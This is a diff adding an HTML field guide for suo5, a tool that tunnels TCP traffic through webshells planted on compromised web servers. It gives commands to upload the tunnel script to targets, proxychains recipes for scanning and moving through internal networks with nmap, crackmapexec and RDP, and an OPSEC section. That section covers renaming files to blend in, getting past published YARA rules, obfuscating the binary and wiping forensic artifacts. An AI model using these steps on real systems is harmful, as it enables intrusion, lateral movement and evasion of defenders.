@@ -1,0 +1,278 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>suo5 Field Guide</title>
+<style>
+:root{--bg:#0f1117;--surface:#181b23;--border:#2a2e3a;--text:#c9cdd6;--heading:#e8ecf4;--accent:#5b9cf5;--accent2:#7c6df0;--green:#4ec990;--red:#e06c75;--yellow:#e5c07b;--mono:"JetBrains Mono","Fira Code","SF Mono",Consolas,monospace;--sans:"Inter","Segoe UI",system-ui,sans-serif}
+*{margin:0;padding:0;box-sizing:border-box}
+body{background:var(--bg);color:var(--text);font:15px/1.6 var(--sans);padding:2rem 1rem;max-width:960px;margin:0 auto}
+h1{font-size:1.8rem;color:var(--heading);margin-bottom:.25rem}
+h2{font-size:1.2rem;color:var(--accent);margin:2rem 0 .75rem;padding-bottom:.35rem;border-bottom:1px solid var(--border)}
+h3{font-size:1rem;color:var(--heading);margin:1.25rem 0 .5rem}
+p,li{margin-bottom:.5rem}
+ul,ol{padding-left:1.5rem}
+.subtitle{color:var(--text);font-size:.95rem;margin-bottom:1.5rem;opacity:.7}
+code{font-family:var(--mono);font-size:.85em;background:var(--surface);padding:.15em .35em;border-radius:4px;border:1px solid var(--border)}
+pre{background:var(--surface);border:1px solid var(--border);border-radius:6px;padding:1rem;overflow-x:auto;margin:.75rem 0;line-height:1.5}
+pre code{background:none;border:none;padding:0;font-size:.82rem}
+.cmd{color:var(--green)}
+.comment{color:#636d83;font-style:italic}
+.flag{color:var(--yellow)}
+.warn{color:var(--red)}
+table{width:100%;border-collapse:collapse;margin:.75rem 0;font-size:.88rem}
+th,td{text-align:left;padding:.45rem .6rem;border:1px solid var(--border)}
+th{background:var(--surface);color:var(--heading);font-weight:600}
+td code{font-size:.8rem}
+.card{background:var(--surface);border:1px solid var(--border);border-radius:6px;padding:1rem;margin:.75rem 0}
+.card-title{font-weight:600;color:var(--heading);margin-bottom:.4rem}
+.badge{display:inline-block;font-size:.7rem;font-weight:600;padding:.15em .5em;border-radius:3px;text-transform:uppercase;margin-right:.35rem;vertical-align:middle}
+.b-green{background:#1a3a2a;color:var(--green);border:1px solid #2a5a3a}
+.b-yellow{background:#3a3520;color:var(--yellow);border:1px solid #5a5530}
+.b-red{background:#3a1a1a;color:var(--red);border:1px solid #5a2a2a}
+.b-blue{background:#1a2a3a;color:var(--accent);border:1px solid #2a4a6a}
+.toc{list-style:none;padding:0;columns:2;column-gap:2rem}
+.toc li{margin-bottom:.3rem}
+.toc a{color:var(--accent);text-decoration:none}
+.toc a:hover{text-decoration:underline}
+.grid{display:grid;grid-template-columns:1fr 1fr;gap:.75rem}
+@media(max-width:640px){.grid{grid-template-columns:1fr}.toc{columns:1}}
+.note{border-left:3px solid var(--accent);padding:.5rem .75rem;margin:.75rem 0;background:rgba(91,156,245,.06)}
+.note.caution{border-left-color:var(--yellow);background:rgba(229,192,123,.06)}
+.note.danger{border-left-color:var(--red);background:rgba(224,108,117,.06)}
+a{color:var(--accent)}
+footer{margin-top:3rem;padding-top:1rem;border-top:1px solid var(--border);font-size:.8rem;opacity:.5;text-align:center}
+</style>
+</head>
+<body>
+
+<h1>suo5 Field Guide</h1>
+<p class="subtitle">HTTP tunnel for pivoting through webshells &mdash; internal use only</p>
+
+<nav>
+<ul class="toc">
+<li><a href="#overview">Overview</a></li>
+<li><a href="#setup">1. Deploy Server Script</a></li>
+<li><a href="#connect">2. Connect &amp; Tunnel</a></li>
+<li><a href="#modes">3. Connection Modes</a></li>
+<li><a href="#scenarios">4. Common Scenarios</a></li>
+<li><a href="#flags">5. Flag Reference</a></li>
+<li><a href="#iocs">6. IOCs &amp; OPSEC</a></li>
+<li><a href="#troubleshooting">7. Troubleshooting</a></li>
+</ul>
+</nav>
+
+<h2 id="overview">Overview</h2>
+<p>suo5 tunnels TCP traffic through an HTTP connection to a server-side script (JSP/ASPX/PHP) deployed on a compromised web server. It exposes a local SOCKS5 proxy (or direct port-forward) that routes traffic through the target&rsquo;s network.</p>
+
+<div class="grid">
+<div class="card">
+<div class="card-title">You need</div>
+<ul>
+<li>Write access to a web-accessible directory on the target</li>
+<li>The <code>suo5</code> binary on your attack host</li>
+</ul>
+</div>
+<div class="card">
+<div class="card-title">You get</div>
+<ul>
+<li>SOCKS5 proxy into the target&rsquo;s internal network</li>
+<li>Or a direct TCP port-forward to a specific host:port</li>
+</ul>
+</div>
+</div>
+
+<h2 id="setup">1. Deploy the Server Script</h2>
+<p>Upload the appropriate script to the target web server&rsquo;s document root:</p>
+
+<table>
+<tr><th>Platform</th><th>Script</th><th>Typical Path</th></tr>
+<tr><td>Java (Tomcat, JBoss, Jetty, WebLogic, etc.)</td><td><code>assets/java/suo5.jsp</code></td><td><code>/opt/tomcat/webapps/ROOT/s.jsp</code></td></tr>
+<tr><td>.NET (IIS, Exchange)</td><td><code>assets/dotnet/suo5.aspx</code></td><td><code>C:\inetpub\wwwroot\s.aspx</code></td></tr>
+<tr><td>PHP</td><td><code>assets/php/suo5.php</code></td><td><code>/var/www/html/s.php</code></td></tr>
+</table>
+
+<div class="note caution">
+<strong>Rename the file.</strong> The server scripts have no built-in authentication. Your only access control is obscurity of the filename. Never deploy as <code>suo5.jsp</code>.
+</div>
+
+<pre><code><span class="comment"># Example: upload via curl to a writable endpoint</span>
+<span class="cmd">curl</span> -X PUT https://target.corp/owa/auth/report.aspx --data-binary @assets/dotnet/suo5.aspx
+
+<span class="comment"># Or via a webshell you already have</span>
+<span class="cmd">echo</span> "$(base64 assets/java/suo5.jsp)" | webshell_exec "base64 -d > /opt/tomcat/webapps/ROOT/health.jsp"</code></pre>
+
+<h2 id="connect">2. Connect &amp; Start Tunneling</h2>
+
+<h3>Basic SOCKS5 proxy</h3>
+<pre><code><span class="cmd">./suo5</span> <span class="flag">-t</span> https://target.corp/owa/auth/report.aspx</code></pre>
+<p>This auto-detects the best connection mode and starts a SOCKS5 proxy on <code>127.0.0.1:1111</code>.</p>
+
+<h3>Use it with proxychains</h3>
+<pre><code><span class="comment"># /etc/proxychains4.conf</span>
+strict_chain
+proxy_dns
+[ProxyList]
+socks5 127.0.0.1 1111
+
+<span class="comment"># Now tunnel any tool</span>
+<span class="cmd">proxychains4</span> nmap -sT -Pn 10.0.0.0/24 -p 445,3389,22
+<span class="cmd">proxychains4</span> ssh admin@10.0.0.50
+<span class="cmd">proxychains4</span> crackmapexec smb 10.0.0.0/24</code></pre>
+
+<h3>Direct port-forward (skip SOCKS5)</h3>
+<pre><code><span class="comment"># Forward local :3389 to internal RDP host</span>
+<span class="cmd">./suo5</span> <span class="flag">-t</span> https://target.corp/health.jsp <span class="flag">-f</span> 10.0.0.50:3389 <span class="flag">-l</span> 127.0.0.1:3389
+
+<span class="comment"># Connect with your RDP client</span>
+<span class="cmd">xfreerdp</span> /v:127.0.0.1:3389 /u:admin</code></pre>
+
+<h2 id="modes">3. Connection Modes</h2>
+
+<div class="grid">
+<div class="card">
+<div class="card-title"><span class="badge b-green">Best</span> full</div>
+<p>True bidirectional chunked-transfer HTTP. Fastest. Requires the middleware to support streaming both directions without buffering.</p>
+<pre><code><span class="cmd">./suo5</span> <span class="flag">-t</span> URL <span class="flag">--mode</span> full</code></pre>
+</div>
+<div class="card">
+<div class="card-title"><span class="badge b-blue">Good</span> half</div>
+<p>Chunked response + separate request uploads. Works behind nginx reverse proxies that buffer request bodies.</p>
+<pre><code><span class="cmd">./suo5</span> <span class="flag">-t</span> URL <span class="flag">--mode</span> half</code></pre>
+</div>
+<div class="card">
+<div class="card-title"><span class="badge b-yellow">Compat</span> classic</div>
+<p>Short HTTP request/response polling. Slowest but works through CDNs, WAFs, Burp. The only mode that supports <code>--proxy</code> interception.</p>
+<pre><code><span class="cmd">./suo5</span> <span class="flag">-t</span> URL <span class="flag">--mode</span> classic</code></pre>
+</div>
+<div class="card">
+<div class="card-title"><span class="badge b-green">Default</span> auto</div>
+<p>Sends a timed probe and picks the best mode: &lt;3s &rarr; full, 3&ndash;5s &rarr; half, &gt;5s &rarr; classic.</p>
+<pre><code><span class="cmd">./suo5</span> <span class="flag">-t</span> URL <span class="flag">--mode</span> auto</code></pre>
+</div>
+</div>
+
+<h2 id="scenarios">4. Common Scenarios</h2>
+
+<h3>Behind nginx reverse proxy</h3>
+<pre><code><span class="comment"># Auto-detection will usually pick half; force it if needed</span>
+<span class="cmd">./suo5</span> <span class="flag">-t</span> https://target.corp/health.jsp <span class="flag">--mode</span> half</code></pre>
+
+<h3>Load-balanced target</h3>
+<pre><code><span class="comment"># Deploy script to ALL backends. Use -r to pin to one backend.</span>
+<span class="cmd">./suo5</span> <span class="flag">-t</span> https://lb.target.corp/health.jsp <span class="flag">-r</span> http://10.0.0.5:8080/health.jsp</code></pre>
+
+<h3>Through Burp / upstream HTTP proxy</h3>
+<pre><code><span class="comment"># Must use classic mode for proxy interception</span>
+<span class="cmd">./suo5</span> <span class="flag">-t</span> https://target.corp/health.jsp <span class="flag">--mode</span> classic <span class="flag">--proxy</span> http://127.0.0.1:8080</code></pre>
+
+<h3>Custom headers (auth cookies, tokens)</h3>
+<pre><code><span class="cmd">./suo5</span> <span class="flag">-t</span> URL <span class="flag">-H</span> "Cookie: session=abc123" <span class="flag">-H</span> "Authorization: Bearer tok"</code></pre>
+
+<h3>Protect the local SOCKS5 listener</h3>
+<pre><code><span class="cmd">./suo5</span> <span class="flag">-t</span> URL <span class="flag">--auth</span> myuser:mypass <span class="flag">-l</span> 0.0.0.0:1080</code></pre>
+
+<h3>Proxy buffering issues (empty responses)</h3>
+<pre><code><span class="comment"># Flush buffers with junk data</span>
+<span class="cmd">./suo5</span> <span class="flag">-t</span> URL <span class="flag">--jk</span> 8192</code></pre>
+
+<h2 id="flags">5. Flag Reference</h2>
+
+<table>
+<tr><th>Flag</th><th>Default</th><th>Notes</th></tr>
+<tr><td><code>-t, --target</code></td><td>&mdash;</td><td><span class="warn">Required.</span> URL to the deployed server script.</td></tr>
+<tr><td><code>-l, --listen</code></td><td><code>127.0.0.1:1111</code></td><td>Local SOCKS5 (or forward) bind address.</td></tr>
+<tr><td><code>--mode</code></td><td><code>auto</code></td><td><code>auto</code> | <code>full</code> | <code>half</code> | <code>classic</code></td></tr>
+<tr><td><code>-f, --forward</code></td><td>&mdash;</td><td>Port-forward target <code>host:port</code>. Replaces SOCKS5.</td></tr>
+<tr><td><code>-r, --redirect</code></td><td>&mdash;</td><td>Backend URL to bypass load balancers.</td></tr>
+<tr><td><code>--auth</code></td><td>&mdash;</td><td>SOCKS5 creds <code>user:pass</code>. Empty = no auth.</td></tr>
+<tr><td><code>--proxy</code></td><td>&mdash;</td><td>Upstream proxy. <code>socks5://</code> or <code>http://</code>. Repeatable.</td></tr>
+<tr><td><code>-H, --header</code></td><td>&mdash;</td><td>Extra HTTP header. Repeatable.</td></tr>
+<tr><td><code>--ua</code></td><td>random</td><td>Override User-Agent (random desktop UA by default).</td></tr>
+<tr><td><code>-m, --method</code></td><td><code>POST</code></td><td>HTTP method for tunnel requests.</td></tr>
+<tr><td><code>--timeout</code></td><td><code>5</code></td><td>Request timeout in seconds.</td></tr>
+<tr><td><code>-S, --max-body-size</code></td><td><code>524288</code></td><td>Max request body (bytes). Lower for restrictive WAFs.</td></tr>
+<tr><td><code>--retry</code></td><td><code>1</code></td><td>Request retry count.</td></tr>
+<tr><td><code>--qps</code></td><td><code>6</code></td><td>Poll rate (classic mode only).</td></tr>
+<tr><td><code>--qi</code></td><td><code>200</code></td><td>Poll interval ms (classic mode only).</td></tr>
+<tr><td><code>--jk, --dirty-size</code></td><td><code>0</code></td><td>Junk bytes to flush proxy buffers.</td></tr>
+<tr><td><code>--jar</code></td><td>off</td><td>Enable cookie jar (auto-enabled for PHP).</td></tr>
+<tr><td><code>--nh, --no-heartbeat</code></td><td>off</td><td>Disable 5s keepalive heartbeat.</td></tr>
+<tr><td><code>--ng, --no-gzip</code></td><td>off</td><td>Disable gzip (legacy server compat).</td></tr>
+<tr><td><code>--nb, --no-browser-headers</code></td><td>off</td><td>Disable browser impersonation headers.</td></tr>
+<tr><td><code>-E, --exclude-domain</code></td><td>&mdash;</td><td>Domain to exclude from proxying. Repeatable.</td></tr>
+<tr><td><code>-d, --debug</code></td><td>off</td><td>Verbose output.</td></tr>
+<tr><td><code>-c, --config</code></td><td>&mdash;</td><td>JSON config file (all flags as fields).</td></tr>
+</table>
+
+<h2 id="iocs">6. IOCs &amp; OPSEC Notes</h2>
+
+<div class="note danger">
+<strong>Review before engagement.</strong> These are artifacts defenders and IR teams will look for.
+</div>
+
+<h3>On-Disk (Server Script)</h3>
+<div class="card">
+<ul>
+<li><strong>File on disk:</strong> The JSP/ASPX/PHP file itself is the primary IOC. Rename to blend with the application (e.g. <code>health.jsp</code>, <code>diagnostics.aspx</code>).</li>
+<li><strong>File size:</strong> All three scripts are under 100KB. YARA rules may filter on <code>filesize &lt; 100KB</code>.</li>
+<li><strong>API patterns (ASPX):</strong> Published Synacktiv YARA rule (<code>SYNACKTIV_WEBSHELL_ASPX_Suo5_May25</code>) targets .NET API calls like <code>TcpClient</code>, <code>BinaryReader</code>, <code>BitConverter</code>, XOR byte operations, and the <code>X-Accel-Buffering</code> response header. Current codebase has mitigations for these signatures.</li>
+<li><strong>Compilation artifacts:</strong> JSP files get compiled to <code>.class</code> files in the Tomcat work directory. Clean up <code>$CATALINA_HOME/work/</code> on the target.</li>
+</ul>
+</div>
+
+<h3>Network / Wire</h3>
+<div class="card">
+<ul>
+<li><strong>Content-Type:</strong> Responses use <code>application/octet-stream</code>. Unusual for normal web traffic.</li>
+<li><strong>Response header:</strong> <code>X-Accel-Buffering: no</code> is sent in full/half modes. Uncommon outside nginx-proxied streaming apps.</li>
+<li><strong>HTTP method:</strong> All tunnel traffic is <code>POST</code> by default to a single endpoint. High-volume POSTs to one URL is anomalous.</li>
+<li><strong>Request body:</strong> Base64url-encoded binary frames. Not human-readable, not standard form data or JSON.</li>
+<li><strong>Long-lived connections:</strong> In full/half mode, HTTP connections stay open with chunked transfer-encoding for extended periods.</li>
+<li><strong>Heartbeat:</strong> A 5-second keepalive ping is sent by default. Produces regular, periodic POST traffic. Disable with <code>--nh</code>.</li>
+<li><strong>TLS:</strong> Client uses uTLS with randomized ClientHello and ALPN <code>http/1.1</code>. JA3/JA4 fingerprinting is not viable.</li>
+<li><strong>User-Agent:</strong> Rotates through real desktop browser UAs. Consistent within a session. Will appear in web server access logs.</li>
+<li><strong>Browser headers:</strong> Sends <code>sec-ch-ua</code>, <code>sec-fetch-*</code>, <code>accept-language</code> by default to mimic browser requests.</li>
+</ul>
+</div>
+
+<h3>Host (Attack Machine)</h3>
+<div class="card">
+<ul>
+<li><strong>Binary:</strong> Go binary. Synacktiv published a YARA rule for the compiled binary (<code>SYNACKTIV_HKTL_Tunnel_X64_GO_Iox_May25</code> targets iox, not suo5 directly, but binary-level rules may exist). Consider <a href="https://github.com/burrowers/garble">garble</a> for builds.</li>
+<li><strong>Process:</strong> Running process name matches the binary filename. Rename it.</li>
+<li><strong>Listening port:</strong> Default <code>127.0.0.1:1111</code>. Change with <code>-l</code>.</li>
+</ul>
+</div>
+
+<h3>OPSEC Checklist</h3>
+<table>
+<tr><th>Action</th><th>Why</th></tr>
+<tr><td>Rename the server script</td><td>Filename is the easiest IOC</td></tr>
+<tr><td>Use <code>--nh</code> when idle</td><td>Eliminates periodic heartbeat traffic</td></tr>
+<tr><td>Prefer <code>classic</code> mode through proxied/monitored paths</td><td>Short requests are less anomalous than long-lived streams</td></tr>
+<tr><td>Set <code>--ua</code> to match the target app&rsquo;s real user base</td><td>Random UA may not match expected traffic</td></tr>
+<tr><td>Add realistic <code>-H Referer:</code> / <code>-H Cookie:</code> headers</td><td>Blends with legitimate application traffic</td></tr>
+<tr><td>Clean up compiled JSP classes on target</td><td>Forensic artifact in Tomcat work directory</td></tr>
+<tr><td>Monitor your own access logs awareness</td><td>Every request is logged server-side</td></tr>
+</table>
+
+<h2 id="troubleshooting">7. Troubleshooting</h2>
+
+<table>
+<tr><th>Symptom</th><th>Fix</th></tr>
+<tr><td>Handshake fails / 500 error</td><td>Verify the script is accessible: <code>curl -s URL</code> should return 200. Check middleware compatibility.</td></tr>
+<tr><td>Auto-detects classic but full should work</td><td>Reverse proxy is buffering. Try <code>--mode half</code> or <code>--jk 8192</code>.</td></tr>
+<tr><td>Connections drop after ~30s</td><td>Proxy/LB timeout. Use <code>--mode classic</code> or lower <code>--timeout</code>.</td></tr>
+<tr><td>PHP sessions don&rsquo;t stick</td><td>Add <code>--jar</code> to enable cookie jar for session affinity.</td></tr>
+<tr><td>Load balancer sends to wrong backend</td><td>Use <code>-r http://backend-ip:port/path</code> to pin.</td></tr>
+<tr><td>WAF blocks large POSTs</td><td>Lower <code>-S</code> (e.g. <code>-S 65536</code>) and use <code>--mode classic</code>.</td></tr>
+<tr><td>Empty responses / connection reset</td><td>Try <code>--jk 8192</code> to flush proxy buffers with junk data.</td></tr>
+<tr><td>Old Java server errors</td><td>Add <code>--ng</code> to disable gzip compression.</td></tr>
+</table>
+
+<footer>suo5 field guide &mdash; authorized penetration testing use only</footer>
+
+</body>
+</html>
